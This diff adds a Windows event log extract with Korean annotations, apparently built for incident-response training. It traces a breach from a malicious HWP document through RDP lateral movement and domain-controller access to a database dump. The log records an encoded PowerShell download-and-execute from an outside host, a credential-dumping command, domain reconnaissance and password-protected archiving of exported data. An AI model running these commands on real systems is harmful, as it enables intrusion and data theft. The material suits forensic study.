@@ -1,0 +1,184 @@
+# Windows Security Event Log - 주요 이벤트 추출
+# 소스: 10.10.10.112 (parkjy-PC), 10.10.10.87 (leesh-PC), 10.10.20.10 (KDF-DC01)
+# 기간: 2024-11-18 ~ 2024-11-25
+# 추출 도구: wevtutil / Get-WinEvent
+
+================================================================
+[박지연 PC - 10.10.10.112] 초기 감염 관련 이벤트
+================================================================
+
+EventID: 4688 (새 프로세스 생성)
+TimeCreated: 2024-11-18T09:47:23.142+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+NewProcessName: C:\Program Files (x86)\HNC\Office\HOffice11\Bin\hwp.exe
+ParentProcessName: C:\Windows\explorer.exe
+CommandLine: "C:\Program Files (x86)\HNC\Office\HOffice11\Bin\hwp.exe" "C:\Users\parkjy\Downloads\2024_하반기_연봉협상_안내문.hwp"
+
+EventID: 4688
+TimeCreated: 2024-11-18T09:47:31.887+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+NewProcessName: C:\Program Files (x86)\HNC\Office\HOffice11\Bin\gbb.exe
+ParentProcessName: C:\Program Files (x86)\HNC\Office\HOffice11\Bin\hwp.exe
+CommandLine: "C:\Program Files (x86)\HNC\Office\HOffice11\Bin\gbb.exe"
+
+EventID: 4688
+TimeCreated: 2024-11-18T09:47:33.204+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+NewProcessName: C:\Windows\System32\cmd.exe
+ParentProcessName: C:\Program Files (x86)\HNC\Office\HOffice11\Bin\gbb.exe
+CommandLine: cmd.exe /c powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwAHMAOgAvAC8AYwBkAG4ALQBzAHQAbwByAGEAZwBlAC4AZABhAHIAawBjAGwAbwB1AGQALgBsAGkAdgBlAC8AYQBzAHMAZQB0AHMALwB1AHAAZABhAHQAZQAuAGQAYQB0ACcAKQA=
+
+EventID: 4688
+TimeCreated: 2024-11-18T09:47:33.892+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+NewProcessName: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentProcessName: C:\Windows\System32\cmd.exe
+CommandLine: powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwAHMAOgAvAC8AYwBkAG4ALQBzAHQAbwByAGEAZwBlAC4AZABhAHIAawBjAGwAbwB1AGQALgBsAGkAdgBlAC8AYQBzAHMAZQB0AHMALwB1AHAAZABhAHQAZQAuAGQAYQB0ACcAKQA=
+
+EventID: 4688
+TimeCreated: 2024-11-18T09:47:41.556+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+NewProcessName: C:\Users\parkjy\AppData\Local\Temp\update.exe
+ParentProcessName: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine: "C:\Users\parkjy\AppData\Local\Temp\update.exe"
+
+================================================================
+[박지연 PC - 10.10.10.112] RDP 아웃바운드
+================================================================
+
+EventID: 4648 (명시적 자격증명 로그온 시도)
+TimeCreated: 2024-11-20T14:23:08.331+09:00
+Computer: PARKJY-PC
+SubjectUserName: parkjy
+TargetUserName: lee.sh
+TargetServerName: 10.10.10.87
+ProcessName: C:\Windows\System32\mstsc.exe
+
+================================================================
+[이승호 PC - 10.10.10.87] RDP 인바운드 / 자격증명 수집
+================================================================
+
+EventID: 4624 (로그온 성공)
+TimeCreated: 2024-11-20T14:23:12.773+09:00
+Computer: LEESH-PC
+LogonType: 10 (RemoteInteractive - RDP)
+TargetUserName: lee.sh
+IpAddress: 10.10.10.112
+WorkstationName: PARKJY-PC
+
+EventID: 4688
+TimeCreated: 2024-11-20T14:35:22.109+09:00
+Computer: LEESH-PC
+SubjectUserName: lee.sh
+NewProcessName: C:\Windows\Temp\m.exe
+ParentProcessName: C:\Windows\System32\cmd.exe
+CommandLine: C:\Windows\Temp\m.exe sekurlsa::logonpasswords
+
+EventID: 4688
+TimeCreated: 2024-11-20T14:40:15.882+09:00
+Computer: LEESH-PC
+SubjectUserName: lee.sh
+NewProcessName: C:\Windows\System32\net.exe
+ParentProcessName: C:\Windows\System32\cmd.exe
+CommandLine: net group "Domain Admins" /domain
+
+EventID: 4688
+TimeCreated: 2024-11-20T14:41:03.221+09:00
+Computer: LEESH-PC
+SubjectUserName: lee.sh
+NewProcessName: C:\Windows\System32\nltest.exe
+ParentProcessName: C:\Windows\System32\cmd.exe
+CommandLine: nltest /dclist:kdf.local
+
+================================================================
+[AD DC - 10.10.20.10] 도메인 관리자 로그온
+================================================================
+
+EventID: 4624
+TimeCreated: 2024-11-21T10:12:33.445+09:00
+Computer: KDF-DC01
+LogonType: 3 (Network - PsExec)
+TargetUserName: lee.sh
+IpAddress: 10.10.10.87
+AuthenticationPackageName: NTLM
+
+EventID: 4672 (특수 권한 할당)
+TimeCreated: 2024-11-21T10:12:33.501+09:00
+Computer: KDF-DC01
+SubjectUserName: lee.sh
+PrivilegeList: SeDebugPrivilege, SeBackupPrivilege, SeRestorePrivilege, SeTakeOwnershipPrivilege
+
+EventID: 4688
+TimeCreated: 2024-11-21T10:15:44.887+09:00
+Computer: KDF-DC01
+SubjectUserName: lee.sh
+NewProcessName: C:\Windows\System32\cmd.exe
+ParentProcessName: C:\Windows\PSEXESVC.exe
+CommandLine: cmd.exe
+
+EventID: 7045 (서비스 설치 - System 로그)
+TimeCreated: 2024-11-21T10:12:30.112+09:00
+Computer: KDF-DC01
+ServiceName: PSEXESVC
+ServiceFileName: %SystemRoot%\PSEXESVC.exe
+ServiceType: user mode service
+StartType: demand start
+AccountName: LocalSystem
+
+================================================================
+[DB서버 - 10.10.20.50] 데이터 접근
+================================================================
+
+EventID: 4624
+TimeCreated: 2024-11-23T23:10:05.667+09:00
+Computer: KDF-DB01
+LogonType: 3 (Network)
+TargetUserName: lee.sh
+IpAddress: 10.10.20.10
+
+EventID: 4688
+TimeCreated: 2024-11-23T23:14:22.334+09:00
+Computer: KDF-DB01
+SubjectUserName: lee.sh
+NewProcessName: C:\Windows\System32\sqlcmd.exe
+CommandLine: sqlcmd -S 10.10.20.50 -U sa -P [REDACTED] -Q "SELECT * FROM KDF_PROD.dbo.Transactions WHERE TransDate > '2024-01-01'" -o C:\Temp\export.csv
+
+EventID: 4688
+TimeCreated: 2024-11-24T01:30:11.998+09:00
+Computer: KDF-DB01
+SubjectUserName: lee.sh
+NewProcessName: C:\Temp\7za.exe
+CommandLine: 7za.exe a -pDV2024! -v50m C:\Temp\data.7z C:\Temp\export.csv
+
+================================================================
+[박지연 PC - 10.10.10.112] 비정상 로그온 실패 (탐지 단서)
+================================================================
+
+EventID: 4625 (로그온 실패)
+TimeCreated: 2024-11-20T14:20:01.112+09:00
+Computer: LEESH-PC
+TargetUserName: administrator
+IpAddress: 10.10.10.112
+FailureReason: %%2313 (Unknown user name or bad password)
+LogonType: 3
+
+EventID: 4625
+TimeCreated: 2024-11-20T14:20:03.445+09:00
+Computer: LEESH-PC
+TargetUserName: admin
+IpAddress: 10.10.10.112
+FailureReason: %%2313
+LogonType: 3
+
+EventID: 4625
+TimeCreated: 2024-11-20T14:20:05.778+09:00
+Computer: LEESH-PC
+TargetUserName: lee.sh
+IpAddress: 10.10.10.112
+FailureReason: %%2313
+LogonType: 3
